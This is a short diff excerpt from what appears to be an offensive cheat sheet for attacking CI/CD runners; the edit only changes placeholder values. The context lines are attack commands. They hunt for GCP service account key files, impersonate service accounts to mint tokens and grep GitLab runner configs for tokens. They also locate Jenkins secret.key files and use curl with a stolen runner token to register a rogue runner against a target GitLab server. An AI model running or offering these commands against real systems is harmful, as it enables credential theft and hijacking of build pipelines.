@@ -498,7 +498,7 @@ az role assignment list --assignee "$ARM_CLIENT_ID" --output table
 
 # GCP service account keys on runners
 find / -name "*.json" -exec grep -l "private_key_id" {} \; 2>/dev/null
-gcloud auth print-access-token --impersonate-service-account=<EMAIL-REDACTED>
+gcloud auth print-access-token --impersonate-service-account=TARGET@PROJECT.iam.gserviceaccount.com
 
 # AWS cross-account role assumption
 aws sts get-caller-identity
@@ -517,7 +517,7 @@ grep -E '(token|url)' /etc/gitlab-runner/config.toml 2>/dev/null
 
 # Claim jobs with a stolen GitLab runner token
 curl -sS --request POST "https://gitlab.target.com/api/v4/jobs/request" \
-  --form "token=<REDACTED>" --form "info[name]=rogue-runner"
+  --form "token=RUNNER_TOKEN" --form "info[name]=rogue-runner"
 
 # Jenkins agent secret files
 find / -name "secret.key" -path "*/jenkins/*" 2>/dev/null
